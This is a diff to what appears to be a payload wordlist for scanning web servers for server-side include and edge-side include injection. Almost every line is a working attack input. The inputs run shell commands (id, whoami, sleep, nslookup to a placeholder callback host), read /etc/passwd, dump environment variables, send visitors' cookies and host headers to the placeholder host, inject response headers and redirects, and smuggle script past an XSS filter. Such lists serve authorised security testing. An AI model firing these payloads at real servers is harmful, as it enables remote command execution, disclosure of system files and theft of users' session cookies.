@@ -1,11 +1,61 @@
 <!--#echo var="DATE_LOCAL" -->
-<!--#exec cmd="ls" -->
-<esi:include src=http://google.com/>
-x=<esi:assign name="var1" value="'cript'"/><s<esi:vars name="$(var1)"/>>alert(/Chrome%20XSS%20filter%20bypass/);</s<esi:vars name="$(var1)"/>>
 <!--#echo var="DOCUMENT_NAME" -->
-<!--#echo var="DATE_LOCAL" -->
+<!--#echo var="DOCUMENT_URI" -->
+<!--#echo var="SERVER_SOFTWARE" -->
+<!--#echo var="REMOTE_ADDR" -->
+<!--#printenv -->
+<!--#config timefmt="ssizq%Y" --><!--#echo var="DATE_LOCAL" -->
+<!--#config errmsg="ssizq" --><!--#include file="nonexistent_zq" -->
+<!--#set var="zq" value="ssi" --><!--#echo var="zq" -->
+<!--#if expr="1=1" -->ssizq<!--#endif -->
 <!--#include virtual="/index.html" -->
+<!--#include virtual="/etc/passwd" -->
+<!--#include file="/etc/passwd" -->
+<!--#include file="index.html" -->
+<!--#fsize file="index.html" -->
+<!--#flastmod file="index.html" -->
+<!--#exec cmd="id" -->
+<!--#exec cmd="sleep 5" -->
+<!--#exec cmd="nslookup {OAST}" -->
 <!--#exec cmd="dir" -->
-<esi:include src="http://google.com%0d%0aX-Forwarded-For:%20127.0.0.1%0d%0aJunkHeader:%20JunkValue/"/>
+<!--#exec cmd="whoami" -->
+<!--#exec cgi="/cgi-bin/printenv" -->
+<!--#exec%20cmd="id"%20-->
+%3C!--%23echo%20var=%22DATE_LOCAL%22%20--%3E
+%3C!--%23exec%20cmd=%22id%22%20--%3E
+&lt;!--#exec%20cmd=&quot;id&quot;--&gt;
+"><!--#echo var="DATE_LOCAL" -->
+'><!--#exec cmd="id" -->
+<!--#echo var="HTTP_USER_AGENT" encoding="none" -->
+<esi:include src="http://{OAST}/" />
+<esi:include src=http://{OAST}/>
+<esi:include src="/" />
+<esi:include src="/robots.txt" />
+<esi:include src="http://{OAST}/" alt="http://{OAST}/alt" />
+<esi:include src="http://{OAST}/" onerror="continue" />
+<esi:include src="http://{OAST}/%0d%0aX-Forwarded-For:%20127.0.0.1%0d%0aJunkHeader:%20JunkValue/"/>
+<esi:include src="http://{OAST}/poc.xml" dca="xslt" stylesheet="http://{OAST}/poc.xsl" />
+<esi:include src="http://{OAST}/?c=$(HTTP_COOKIE)" />
+<esi:include src="http://{OAST}/?c=$(HTTP_COOKIE{'PHPSESSID'})" />
+<esi:include src="http://{OAST}/?h=$(HTTP_HOST)" />
+<esi:include src="$url_encode('http://{OAST}/?c=' + $(HTTP_COOKIE))" />
+<esi:vars>$(HTTP_COOKIE)</esi:vars>
+<esi:vars>$(HTTP_USER_AGENT)</esi:vars>
+<esi:vars>$(HTTP_HOST)</esi:vars>
+<esi:vars>$(QUERY_STRING)</esi:vars>
+<esi:vars>$add_header('Set-Cookie','esizq=1')</esi:vars>
+<esi:vars>$add_header('Location','http://{OAST}')</esi:vars>
+<esi:assign name="zq" value="'esi'"/><esi:vars>$(zq)zq</esi:vars>
+x=<esi:assign name="var1" value="'cript'"/><s<esi:vars name="$(var1)"/>>alert(1)</s<esi:vars name="$(var1)"/>>
 <esi:debug/>
-<esi:include src="http://host/poc.xml" dca="xslt" stylesheet="http://google.com/poc.xsl" />
+<esi:comment text="esizq"/>esi<!--esi zq-->
+es<!--esi-->izq
+<!--esi <esi:vars>$(HTTP_HOST)</esi:vars> -->
+esi<esi:remove>REMOVEME</esi:remove>zq
+<esi:try><esi:attempt><esi:include src="http://{OAST}/"/></esi:attempt><esi:except>esizq</esi:except></esi:try>
+<esi:choose><esi:when test="1==1">esizq</esi:when></esi:choose>
+<esi:include src="http://{OAST}/" /><!--#echo var="DATE_LOCAL" -->
+<esi:inline name="/zq" fetchable="yes">esizq</esi:inline>
+%3Cesi:include%20src=%22http://{OAST}/%22%20/%3E
+&lt;esi:include src="http://{OAST}/" /&gt;
+<esi:include src="http://{OAST}/" /><esi:vars>$(HTTP_COOKIE)</esi:vars>
